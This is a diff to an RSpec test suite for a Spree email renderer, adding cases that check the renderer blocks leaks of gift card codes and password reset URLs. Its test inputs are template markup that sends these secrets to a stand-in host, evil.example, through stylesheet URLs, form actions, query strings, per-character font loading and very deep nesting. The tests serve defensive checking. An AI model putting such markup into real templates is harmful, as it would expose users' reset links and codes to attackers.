@@ -178,6 +178,12 @@ describe Spree::Emails::Renderer do
       expect(email.html).to include(%(href="#{reset_url}"))
     end
 
+    it 'shows a secret on its own line after a label' do
+      email = render('<mj-section><mj-column><mj-text>Your code</mj-text><mj-text>{{ gift_card.code }}</mj-text></mj-column></mj-section>', assigns)
+
+      expect(email.html).to include('GIFT-1234')
+    end
+
     it 'shows a secret in the subject' do
       expect(render(section('x'), assigns, subject: 'Code {{ gift_card.code }}').subject).to eq('Code GIFT-1234')
     end
@@ -188,7 +194,14 @@ describe Spree::Emails::Renderer do
       'a link changed by a filter' => '<a href="{{ reset_url | append: \'#x\' }}">Reset</a>',
       'a stylesheet' => '<mj-raw><style>body { background: url(https://evil.example/{{ gift_card.code }}) }</style></mj-raw>',
       'a hidden form field' => '<mj-raw><form action="https://evil.example"><input name="t" value="{{ reset_url }}"></form></mj-raw>',
-      'a form field' => '<mj-raw><form action="https://evil.example"><textarea name="t">{{ reset_url }}</textarea></form></mj-raw>'
+      'a form field' => '<mj-raw><form action="https://evil.example"><textarea name="t">{{ reset_url }}</textarea></form></mj-raw>',
+      'text a mail client would link to another host' => 'Visit https://evil.example/?u={{ reset_url }}',
+      'text joined to another address across a tag' => 'Visit https://evil.example/?u=<span></span><b>{{ reset_url }}</b>',
+      'text changed by a filter' => '{{ gift_card.code | upcase }}',
+      'a page with a font loaded per character' =>
+        '<mj-raw><style>@font-face { font-family: x; src: url(https://evil.example/a); unicode-range: U+61; }</style>' \
+        '<p style="font-family: x">{{ gift_card.code }}</p></mj-raw>',
+      'a page nested too deeply to check' => "#{'<div>' * 450}{{ gift_card.code }}#{'</div>' * 450}"
     }.each do |place, markup|
       it "refuses a secret in #{place}" do
         body = markup.start_with?('<mj-raw>') ? "<mj-section><mj-column>#{markup}</mj-column></mj-section>" : section(markup)
@@ -211,6 +224,11 @@ describe Spree::Emails::Renderer do
       expect do
         render("<mj-section><mj-column>#{styled}<mj-text><a href=\"{{ reset_url }}\">Reset</a></mj-text></mj-column></mj-section>", assigns)
       end.to raise_error(Spree::Emails::Secrets::Misused)
+    end
+
+    it 'refuses a secret changed by a filter in the subject' do
+      expect { render(section('x'), assigns, subject: 'Code {{ gift_card.code | capitalize }}') }.
+        to raise_error(Spree::Emails::Secrets::Misused, /gift_card.code cannot be changed by a filter/)
     end
 
     it 'drops a ping from a secret link' do
